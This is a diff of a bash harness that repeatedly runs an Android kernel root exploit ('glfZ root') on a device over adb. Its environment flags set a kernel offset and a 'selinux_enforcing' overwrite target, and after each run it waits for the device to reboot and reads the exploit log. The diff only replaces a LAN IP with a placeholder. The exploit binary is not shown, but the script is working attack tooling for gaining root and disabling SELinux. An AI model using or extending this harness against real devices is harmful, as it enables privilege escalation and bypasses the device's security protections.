@@ -1,5 +1,5 @@
 #!/bin/bash
-ADB="adb -s 192.168.31.142:5555"; BIN=/tmp/glf.e2
+ADB="adb -s <dev>:5555"; BIN=/tmp/glf.e2
 for t in $(seq 1 30); do timeout 8 $ADB connect >/dev/null 2>&1
   U=$(timeout 8 $ADB shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt 40 ] 2>/dev/null && break; sleep 8; done
@@ -9,5 +9,5 @@ echo "md5=$(timeout 20 $ADB shell 'md5sum /data/local/tmp/glfZ'|cut -d' ' -f1|tr
 # CLEAN1(MCAST布局, family=0 → 预期 -99) + 靶=selinux_enforcing-8：若拷贝真发生，就会打到只读页
 timeout 150 $ADB shell 'cd /data/local/tmp && rm -f gl12.log; G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_REL=0x24651f8 G12_R1_RIGHT=0 G12_TASK_FROM_CUR=1 G12_WALK_SCHED=1 G12_SKIP_TRIGGER=1 timeout 45 ./glfZ root > oV.txt 2>&1; echo rc=$?' 2>&1|tail -2
 sleep 30
-for i in $(seq 1 20); do timeout 8 adb connect 192.168.31.142:5555 >/dev/null 2>&1; U=$(timeout 8 adb -s 192.168.31.142:5555 shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && [ "$U" -gt 40 ] 2>/dev/null && { echo "up=$U"; break; }; sleep 10; done
-timeout 20 adb -s 192.168.31.142:5555 shell 'tail -3 /data/local/tmp/gl12.log 2>/dev/null' 2>&1|head -4
+for i in $(seq 1 20); do timeout 8 adb connect <dev>:5555 >/dev/null 2>&1; U=$(timeout 8 adb -s <dev>:5555 shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && [ "$U" -gt 40 ] 2>/dev/null && { echo "up=$U"; break; }; sleep 10; done
+timeout 20 adb -s <dev>:5555 shell 'tail -3 /data/local/tmp/gl12.log 2>/dev/null' 2>&1|head -4
